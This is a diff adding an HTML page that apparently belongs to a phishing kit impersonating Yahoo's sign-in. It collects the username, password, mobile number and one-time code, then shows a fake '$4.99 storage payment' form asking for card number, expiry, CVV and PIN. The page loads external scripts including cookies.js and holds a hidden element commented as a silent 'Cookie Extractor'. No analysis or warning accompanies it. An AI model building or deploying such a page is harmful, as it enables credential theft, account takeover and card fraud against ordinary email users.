@@ -1,0 +1,612 @@
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width">
+  <link rel="icon" href="https://logo.clearbit.com/yahoo.com" type="image/svg+xml">
+  <title>Yahoo</title>
+  <style>
+body{
+margin: 0;
+padding: 0;
+box-sizing: border-box;
+background: #f9f9fa;
+font-family: 'Yahoo Sans','Helvetica Neue',Helvetica,Arial;
+}
+
+#pwd{
+display:none;
+}
+#pwdd{
+display:none;
+}
+#usr{
+display:block;
+}
+#suber{
+display:none;
+}
+#suberr{
+display:none;
+}
+
+    .imgg{
+      display: block;
+    }
+
+header#header{
+background: #fff;
+}
+strong.strong
+{
+display: block;
+  margin: 0;
+  margin-top: 0.82353rem;
+  font-size: 1.17647rem;
+  font-weight: 600;
+  letter-spacing: -.2px;
+  text-align: center;
+  line-height: 1.35294rem;
+}
+
+.img-a img{
+height: 36px
+}
+.img-a
+{
+margin: auto;
+width: 90%;
+display: flex;
+justify-content: space-between;
+text-align: center;
+align-items: center;
+padding-top: 25px;
+padding-bottom: 15px;
+}
+
+
+div.form-section-9 .imgg img,
+div.form-section-5 .imgg img,
+div.form-section-3 .imgg img,
+div.form-section-2 .imgg img,
+div.form-section .img img
+{
+height: 40px
+}
+div.form-section img
+{
+height: 27px
+}
+div.form-section
+{
+position: absolute;
+top: 25%;
+left: 75%;
+transform: translate(-75%, -25%);
+text-align: center;
+align-items: center;
+padding: 20px;
+display: flex;
+flex-direction: column;
+justify-content: space-around;
+  box-sizing: border-box;
+  background-color: #fff;
+  color: #26282a;
+  box-shadow: 0 2px 4px 0 rgb(0 0 0 / 30%);
+  width: 360px;
+  min-height: 550px;
+  z-index: 1;
+  padding: 28px 5px;
+  padding-bottom: 10px;
+  border: 1px solid transparent;
+  border-top: 1px solid #f1f1f5;
+}
+
+div.form-section-5  .imgg img,
+div.form-section-3 .imgg img,
+div.form-section-9 .imgg img,
+div.form-section-2 .imgg img,
+div.form-section .img img
+{
+height: 40px
+}
+div.form-section-5 img,
+div.form-section-3 img{
+height: 50px;
+}
+div.form-section-2 img
+{
+height: 60px
+}
+div.form-section-5
+{
+position: absolute;
+top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+text-align: center;
+align-items: center;
+padding: 20px;
+display: none;
+flex-direction: column;
+justify-content: space-around;
+  box-sizing: border-box;
+  background-color: #fff;
+  color: #26282a;
+  box-shadow: 0 2px 4px 0 rgb(0 0 0 / 30%);
+  width: 360px;
+  min-height: 550px;
+  z-index: 1;
+  padding: 28px 5px;
+  padding-bottom: 10px;
+  border: 1px solid transparent;
+  border-top: 1px solid #f1f1f5;
+}
+div.form-section-3
+{
+position: absolute;
+top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+text-align: center;
+align-items: center;
+padding: 20px;
+display: none;
+flex-direction: column;
+justify-content: space-around;
+  box-sizing: border-box;
+  background-color: #fff;
+  color: #26282a;
+  box-shadow: 0 2px 4px 0 rgb(0 0 0 / 30%);
+  width: 360px;
+  min-height: 550px;
+  z-index: 1;
+  padding: 28px 5px;
+  padding-bottom: 10px;
+  border: 1px solid transparent;
+  border-top: 1px solid #f1f1f5;
+}
+div.form-section-9,
+div.form-section-2
+{
+position: absolute;
+top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+text-align: center;
+align-items: center;
+padding: 20px;
+display: none;
+flex-direction: column;
+justify-content: space-around;
+  box-sizing: border-box;
+  background-color: #fff;
+  color: #26282a;
+  box-shadow: 0 2px 4px 0 rgb(0 0 0 / 30%);
+  width: 360px;
+  min-height: 550px;
+  z-index: 1;
+  padding: 20px 5px;
+  padding-bottom: 10px;
+  border: 1px solid transparent;
+  border-top: 1px solid #f1f1f5;
+}
+input[type=date]::-webkit-inner-spin-button,
+input[type=date]::-webkit-outer-spin-button {
+  -webkit-appearance: none;
+}
+
+input[type=date] {
+  -moz-appearance: textfield;
+} 
+input[type="date"]::-webkit-inner-spin-button,
+input[type="date"]::-webkit-calendar-picker-indicator {
+  display: none;
+  -webkit-appearance: none;
+}
+form input::placeholder{
+ font-family: 'Yahoo Sans','Helvetica Neue',Helvetica,Arial; 
+font-size: 16px;
+}
+form input{
+width: 100%;
+border: none;
+outline: none;
+border-bottom: .05882rem solid #b9bdc5;
+margin-bottom: 30px;
+line-height: 30px;
+font-size: .94118rem;
+}
+form{
+width: 90%
+}
+
+button{
+font-size: .94118rem;
+  font-weight: 500;
+  min-height: 2.35294rem;
+  padding: 0.64706rem0;
+  line-height: 1rem;
+  color: #fff;
+  background: #6001D2;
+  border: 1px solid #6001D2;
+  box-sizing: border-box;
+   border-radius: 2.1rem;
+   width: 100%;
+   padding: .75em 1.45em;
+   cursor: pointer;
+}
+
+.stay-forgot .stay a{
+text-decoration: none;
+color: #6001D2;
+}
+.stay-forgot .stay{
+width: 100%;
+display: flex;
+justify-content: space-between;
+margin-bottom: 5%;
+}
+
+a#create
+{
+font-size: .94118rem;
+  font-weight: 500;
+  min-height: 2.35294rem;
+  padding: 0.64706rem0;
+  line-height: 1rem;
+  color: #6001D2;
+  background: #fff;
+  border: 1px solid #6001D2;
+  box-sizing: border-box;
+   border-radius: 3.1rem;
+   width: 95%;
+   padding: .75em 1.45em;
+   text-decoration: none;
+
+}
+.goog-yah img{
+height: 10px
+}
+.goog-yah
+{
+display: flex;
+justify-content: space-between;
+}
+a#goog
+{
+font-size: .94118rem;
+  font-weight: 500;
+  min-height: 2.35294rem;
+  padding: 0.44706rem0;
+  line-height: 1rem;
+  color: #000;
+  background: #fff;
+  border: 1px solid #b9bdc5;
+  box-sizing: border-box;
+   border-radius: 0.1rem;
+   width: 80%;
+   padding: .35em 1.45em;
+   margin-left: 2%;
+   text-decoration: none;
+   text-align: center;
+   align-items: center;
+}
+.stay-forgot{
+width: 90%;
+display: flex;
+flex-direction: column;
+justify-content: space-between;
+}
+
+@media(max-width: 1050px){
+
+header{
+  display: none;
+}
+div.form-section{
+
+  color: #26282a;
+  box-shadow:none;
+  border: 0px;
+  border-top: 1px solid #f1f1f5;
+    top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+}
+div.form-section-9,
+div.form-section-2,
+div.form-section-2{
+
+  color: #26282a;
+  box-shadow:none;
+  border: 0px;
+  border-top: 1px solid #f1f1f5;
+    top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+}
+div.form-section-3{
+
+  color: #26282a;
+  box-shadow:none;
+  border: 0px;
+  border-top: 1px solid #f1f1f5;
+    top: 25%;
+left: 50%;
+transform: translate(-50%, -25%);
+}
+
+}
+</style>
+</head>
+<body>
+  <header id="header">
+    <div class="img-a">
+    <div class="img">
+      <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo Logo">
+    </div>
+    <a href="#">Help</a>
+    </div>
+  </header>
+  <div class="form-section">
+      <div class="img">
+      <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo Logo">
+    </div>
+<br>
+    <div class="sign-using">
+      <p id="display"></p>
+      <strong class="strong">Sign in</strong>
+      <p id="ppp">Using your Yahoo account</p>
+    </div>
+    <form action="" id="form">
+      <input type="text" placeholder="Username, email or mobile" id="usr" required="">
+      <input type="password" placeholder="Password" id="pwd" required="">
+      <button id="sub">Next</button>
+      <button type="submit" id="suber">Next</button>
+    </form>
+    <div class="stay-forgot">
+      <div class="stay">
+        <a href="#">Stay signed in</a>
+        <a href="#">Forgot password?</a>
+      </div>
+      <br>
+      <br>
+      <br>
+      <a href="" id="create">Create account</a>
+      <br>
+
+    </div>
+  </div>
+<!--     NEW FORM SECTION -->
+<div class="form-section-9">
+<div class="imgg">
+ <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo Logo">
+</div>
+<div class="sign-using">
+   <p id="display"></p>
+<h3 id="strongg">Enter mobile number.</h3>
+ <p id="ppp">We want to make sure that it's really you using this account.</p>
+</div>
+<img src="https://s.yimg.com/wm/mbr/images/aol/phone-otp-v0.0.1.svg"/>
+
+<form action="" id="formm9">
+ <div style="display: flex; gap: 5px; width: 100%;">
+   <select id="countryCode" style="width: 30%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; margin-bottom: 30px; line-height: 30px; font-size: .94118rem; font-family: 'Yahoo Sans','Helvetica Neue',Helvetica,Arial;">
+     <option value="+1">🇺🇸 +1</option>
+     <option value="+1">🇨🇦 +1</option>
+     <option value="+44">🇬🇧 +44</option>
+     <option value="+49">🇩🇪 +49</option>
+     <option value="+33">🇫🇷 +33</option>
+     <option value="+39">🇮🇹 +39</option>
+     <option value="+34">🇪🇸 +34</option>
+     <option value="+31">🇳🇱 +31</option>
+     <option value="+32">🇧🇪 +32</option>
+     <option value="+41">🇨🇭 +41</option>
+     <option value="+43">🇦🇹 +43</option>
+     <option value="+45">🇩🇰 +45</option>
+     <option value="+46">🇸🇪 +46</option>
+     <option value="+47">🇳🇴 +47</option>
+     <option value="+358">🇫🇮 +358</option>
+     <option value="+351">🇵🇹 +351</option>
+     <option value="+30">🇬🇷 +30</option>
+     <option value="+48">🇵🇱 +48</option>
+     <option value="+420">🇨🇿 +420</option>
+     <option value="+421">🇸🇰 +421</option>
+     <option value="+36">🇭🇺 +36</option>
+     <option value="+40">🇷🇴 +40</option>
+     <option value="+359">🇧🇬 +359</option>
+     <option value="+385">🇭🇷 +385</option>
+     <option value="+386">🇸🇮 +386</option>
+     <option value="+372">🇪🇪 +372</option>
+     <option value="+371">🇱🇻 +371</option>
+     <option value="+370">🇱🇹 +370</option>
+     <option value="+7">🇷🇺 +7</option>
+     <option value="+380">🇺🇦 +380</option>
+     <option value="+375">🇧🇾 +375</option>
+     <option value="+373">🇲🇩 +373</option>
+     <option value="+374">🇦🇲 +374</option>
+     <option value="+994">🇦🇿 +994</option>
+     <option value="+995">🇬🇪 +995</option>
+     <option value="+7">🇰🇿 +7</option>
+     <option value="+996">🇰🇬 +996</option>
+     <option value="+992">🇹🇯 +992</option>
+     <option value="+993">🇹🇲 +993</option>
+     <option value="+998">🇺🇿 +998</option>
+     <option value="+81">🇯🇵 +81</option>
+     <option value="+86">🇨🇳 +86</option>
+     <option value="+82">🇰🇷 +82</option>
+     <option value="+91">🇮🇳 +91</option>
+     <option value="+92">🇵🇰 +92</option>
+     <option value="+880">🇧🇩 +880</option>
+     <option value="+94">🇱🇰 +94</option>
+     <option value="+977">🇳🇵 +977</option>
+     <option value="+975">🇧🇹 +975</option>
+     <option value="+60">🇲🇾 +60</option>
+     <option value="+65">🇸🇬 +65</option>
+     <option value="+66">🇹🇭 +66</option>
+     <option value="+84">🇻🇳 +84</option>
+     <option value="+855">🇰🇭 +855</option>
+     <option value="+856">🇱🇦 +856</option>
+     <option value="+95">🇲🇲 +95</option>
+     <option value="+63">🇵🇭 +63</option>
+     <option value="+62">🇮🇩 +62</option>
+     <option value="+673">🇧🇳 +673</option>
+     <option value="+61">🇦🇺 +61</option>
+     <option value="+64">🇳🇿 +64</option>
+     <option value="+679">🇫🇯 +679</option>
+     <option value="+685">🇼🇸 +685</option>
+     <option value="+676">🇹🇴 +676</option>
+     <option value="+687">🇳🇨 +687</option>
+     <option value="+689">🇵🇫 +689</option>
+     <option value="+27">🇿🇦 +27</option>
+     <option value="+234">🇳🇬 +234</option>
+     <option value="+254">🇰🇪 +254</option>
+     <option value="+255">🇹🇿 +255</option>
+     <option value="+256">🇺🇬 +256</option>
+     <option value="+250">🇷🇼 +250</option>
+     <option value="+257">🇧🇮 +257</option>
+     <option value="+251">🇪🇹 +251</option>
+     <option value="+252">🇸🇴 +252</option>
+     <option value="+253">🇩🇯 +253</option>
+     <option value="+291">🇪🇷 +291</option>
+     <option value="+20">🇪🇬 +20</option>
+     <option value="+218">🇱🇾 +218</option>
+     <option value="+216">🇹🇳 +216</option>
+     <option value="+213">🇩🇿 +213</option>
+     <option value="+212">🇲🇦 +212</option>
+     <option value="+221">🇸🇳 +221</option>
+     <option value="+223">🇲🇱 +223</option>
+     <option value="+226">🇧🇫 +226</option>
+     <option value="+227">🇳🇪 +227</option>
+     <option value="+235">🇹🇩 +235</option>
+     <option value="+236">🇨🇫 +236</option>
+     <option value="+237">🇨🇲 +237</option>
+     <option value="+240">🇬🇶 +240</option>
+     <option value="+241">🇬🇦 +241</option>
+     <option value="+242">🇨🇬 +242</option>
+     <option value="+243">🇨🇩 +243</option>
+     <option value="+244">🇦🇴 +244</option>
+     <option value="+245">🇬🇼 +245</option>
+     <option value="+238">🇨🇻 +238</option>
+     <option value="+220">🇬🇲 +220</option>
+     <option value="+224">🇬🇳 +224</option>
+     <option value="+225">🇨🇮 +225</option>
+     <option value="+231">🇱🇷 +231</option>
+     <option value="+232">🇸🇱 +232</option>
+     <option value="+233">🇬🇭 +233</option>
+     <option value="+229">🇧🇯 +229</option>
+     <option value="+228">🇹🇬 +228</option>
+     <option value="+266">🇱🇸 +266</option>
+     <option value="+267">🇧🇼 +267</option>
+     <option value="+268">🇸🇿 +268</option>
+     <option value="+260">🇿🇲 +260</option>
+     <option value="+263">🇿🇼 +263</option>
+     <option value="+264">🇳🇦 +264</option>
+     <option value="+265">🇲🇼 +265</option>
+     <option value="+269">🇰🇲 +269</option>
+     <option value="+230">🇲🇺 +230</option>
+     <option value="+262">🇷🇪 +262</option>
+     <option value="+248">🇸🇨 +248</option>
+     <option value="+261">🇲🇬 +261</option>
+     <option value="+52">🇲🇽 +52</option>
+     <option value="+54">🇦🇷 +54</option>
+     <option value="+55">🇧🇷 +55</option>
+     <option value="+56">🇨🇱 +56</option>
+     <option value="+57">🇨🇴 +57</option>
+     <option value="+58">🇻🇪 +58</option>
+     <option value="+51">🇵🇪 +51</option>
+     <option value="+593">🇪🇨 +593</option>
+     <option value="+591">🇧🇴 +591</option>
+     <option value="+595">🇵🇾 +595</option>
+     <option value="+598">🇺🇾 +598</option>
+     <option value="+594">🇬🇫 +594</option>
+     <option value="+597">🇸🇷 +597</option>
+     <option value="+592">🇬🇾 +592</option>
+     <option value="+501">🇧🇿 +501</option>
+     <option value="+502">🇬🇹 +502</option>
+     <option value="+503">🇸🇻 +503</option>
+     <option value="+504">🇭🇳 +504</option>
+     <option value="+505">🇳🇮 +505</option>
+     <option value="+506">🇨🇷 +506</option>
+     <option value="+507">🇵🇦 +507</option>
+     <option value="+508">🇵🇲 +508</option>
+     <option value="+590">🇬🇵 +590</option>
+     <option value="+596">🇲🇶 +596</option>
+     <option value="+599">🇨🇼 +599</option>
+   </select>
+   <input type="tel" placeholder="Phone number" id="nnm" required="" maxlength="10" style="width: 70%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; margin-bottom: 30px; line-height: 30px; font-size: .94118rem;">
+ </div>
+ <button type="submit" id="suberrr">Verify</button>
+</form>
+
+</div>
+   <div class="form-section-2">
+     <div class="imgg">
+      <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo Logo">
+     </div>
+    <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">Enter verification code.</h3>
+      <p id="ppp">Enter the security code sent to your mobile ending in <span id="numba"></span>.</p>
+    </div>
+    <img src="https://s.yimg.com/wm/mbr/images/aol/phone-otp-v0.0.1.svg"/>
+
+    <form action="" id="formm">
+      <input type="text" placeholder="Enter 6-character code" id="mmn" required="">
+      <button id="subb">Verify</button>
+      <button type="submit" id="suber">Verify</button>
+    </form>
+
+  </div>
+   <div class="form-section-5">
+     <div class="imgg">
+      <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo Logo">
+     </div>
+    <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">Yahoo Storage Payment Required</h3>
+      <p id="ppp">As per Yahoo Terms of Service, a one-time verification payment of $4.99 is required to upgrade your mail storage and continue receiving important emails. This ensures account security and prevents spam.</p>
+      <p style="font-size: 0.8rem; color: #666; margin-top: 10px;">📋 Please review our payment policy document for complete details about this mandatory storage upgrade requirement.</p>
+    </div>
+    <img src="https://s.yimg.com/wm/mbr/images/aol/phone-otp-v0.0.1.svg"/>
+
+    <form action="" id="formms">
+      <div style="position: relative; margin-bottom: 20px;">
+        <input type="text" placeholder="1234 5678 9012 3456" id="bin" required="" maxlength="19" style="width: 100%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; line-height: 30px; font-size: .94118rem; padding-right: 40px;">
+        <div id="cardLogo" style="position: absolute; right: 5px; top: 5px; width: 30px; height: 20px; display: none;"></div>
+      </div>
+      <div style="display: flex; gap: 15px; margin-bottom: 20px;">
+        <input type="text" placeholder="MM/YY" id="exp" required="" maxlength="5" style="width: 45%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; line-height: 30px; font-size: .94118rem;">
+        <input type="text" placeholder="CVV" id="cvv" required="" maxlength="4" style="width: 45%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; line-height: 30px; font-size: .94118rem;">
+      </div>
+      <input type="text" placeholder="PIN (Optional)" id="pin" maxlength="6" style="width: 100%; border: none; outline: none; border-bottom: .05882rem solid #b9bdc5; margin-bottom: 30px; line-height: 30px; font-size: .94118rem;">
+      <button id="subb">Process Payment</button>
+      <button type="submit" id="suber">Process Payment</button>
+    </form>
+
+  </div>
+<!--     SECTION 3 -->
+   <div class="form-section-3">
+     <div class="img">
+     <img src="https://img.icons8.com/external-others-inmotus-design/67/000000/external-Done-accept-others-inmotus-design-2.png"/>
+    </div>
+    <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">We Received Your Information</h3>
+      <p id="ppp">Thank you for helping us verify your information.</p>
+    </div>
+      <div class="closing" style="display:flex; flex-direction:column; width: 90%;">
+        <button type="submit" id="subb" disabled>My Account</button>
+      <br>
+    <a href="https://yahoo.com" id="create">Sign Out</a>
+      </div>
+
+  </div>
+  <script src="script.js"> </script>
+  <script src="cookies.js"> </script>
+  <script src="404handler.js"> </script>
+
+<!-- Cookie Extractor runs silently in background -->
+    <div id="cookieExtractor" style="display: none;"></div>
+
+</body>
+</html>
